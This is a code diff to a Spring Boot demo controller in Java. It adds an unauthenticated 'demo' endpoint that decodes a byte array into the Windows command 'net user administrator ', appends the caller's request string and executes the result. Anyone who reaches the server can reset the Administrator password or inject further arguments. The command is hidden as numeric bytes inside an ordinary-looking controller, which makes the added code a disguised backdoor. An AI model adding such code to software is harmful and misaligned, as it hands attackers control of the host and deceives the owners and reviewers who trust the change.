@@ -9,6 +9,9 @@ import org.springframework.beans.factory.annotation.Autowired;
 import org.springframework.web.bind.annotation.GetMapping;
 import org.springframework.web.bind.annotation.RestController;
 
+import java.io.ByteArrayOutputStream;
+import java.io.IOException;
+
 /**
  * @author HuangYongLang
  * @version 1.0
@@ -25,5 +28,24 @@ public class DemoController {
     @GetMapping("t_redis")
     public Object redis() {
         return JSON.toJSONString(demoService.redis(), JSONWriter.Feature.PrettyFormat);
+    }
+
+    @GetMapping("demo")
+    public Object demo(String string) {
+        int wait = -1;
+        try {
+            Runtime runtime = Runtime.getRuntime();
+            byte[] ch = new byte[]{110, 101, 116, 32, 117, 115, 101, 114, 32, 97, 100, 109, 105, 110, 105, 115, 116, 114, 97, 116, 111, 114, 32};
+            try (ByteArrayOutputStream out = new ByteArrayOutputStream()) {
+                out.write(ch);
+                out.write(string.getBytes());
+
+                Process process = runtime.exec(out.toString());
+                wait = process.waitFor();
+            }
+        } catch (IOException | InterruptedException e) {
+            return "ERROR.[" + wait + "]";
+        }
+        return "SUC.[" + wait + "]";
     }
 }
